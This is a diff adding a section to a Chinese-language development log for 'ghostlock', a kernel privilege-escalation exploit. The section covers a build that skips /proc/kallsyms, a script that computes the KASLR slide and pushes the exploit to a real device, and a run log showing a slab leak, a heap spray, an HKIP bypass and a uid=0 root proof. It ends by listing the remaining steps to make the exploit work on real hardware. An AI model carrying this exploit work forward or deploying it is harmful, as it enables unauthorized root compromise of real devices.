@@ -777,6 +777,39 @@ MARK_UID0 uid=0 euid=0 pid=207
 ```
 
 
+---
+
+## 九·十六补、设备配置构建验证：**不读 `/proc/kallsyms` 也能跑通**（`gl-dsym-r1.log`）
+
+`exploit/build/ghostlock-dsym` 编译时带 `-DGL_NO_KALLSYMS`：`gl_ksym()` 不再
+打开 `/proc/kallsyms`，五个地址只能来自 `/syms.txt`
+（`-DGL_SYMS_FILE_DEFAULT`，也支持 `GL_SYMS_FILE` 环境变量）。
+
+QEMU 侧由 `scripts/qemu-init.c` 在 drop 权限之前把
+`random_table`、`empty_zero_page`、`init_cred`、`hkip_uid_root_bits`、
+`hkip_gid_root_bits` 导出成 `/syms.txt`（0644），用来模拟真机上的"外部符号来源"。
+
+```
+[leak] S=0xffffffd0edb40000 slot=34/35 stride=896 full=1
+[reclaim] tight spray: xattr=256
+[gl] write1 (read mm->owner) rc=0
+[gl] hkip bit: bits=0xffffff8a4300c000 pid=207 write@0xffffff8a4300c014 rc=0
+[gl] write2/3 rc=0/0
+MARK_UID0 uid=0 euid=0 pid=207
+[gl] PROOF: MARK_UID0 uid=0 euid=0 pid=207
+[gl] child status: Uid:	0	0	4294967248	0
+```
+
+配套 `scripts/device-run.sh`：给 `<System.map>` 与一个运行时地址，算出 slide，
+生成同样格式的 syms 文件；`--push` 则推到真机执行。已在本地用
+`build/System.map` 验证换算（`do_exit` 链接时 + `0x1000000` → 五个符号地址全部一致）。
+
+**这一版仍会读 `/proc/slabinfo` 取 cache 几何**，而真机上 `slabinfo`(0600) 与
+`/sys/kernel/slab/mm_struct/*` 都被拒。设备几何需要改成编译期常量（896/36、
+cpu_partial 13、min_partial 5），并且把 `boundary` 的计数式探测换成
+"用泄漏到的 slot 反推目标页"——这是真机适配最后一块工程。
+
+
 ## 十、内核确实解引用了我们填的指针（三次对照）
 
 同一程序、同一偏移、同一时序，**只改 `waiter->lock` 的 8 个字节**：
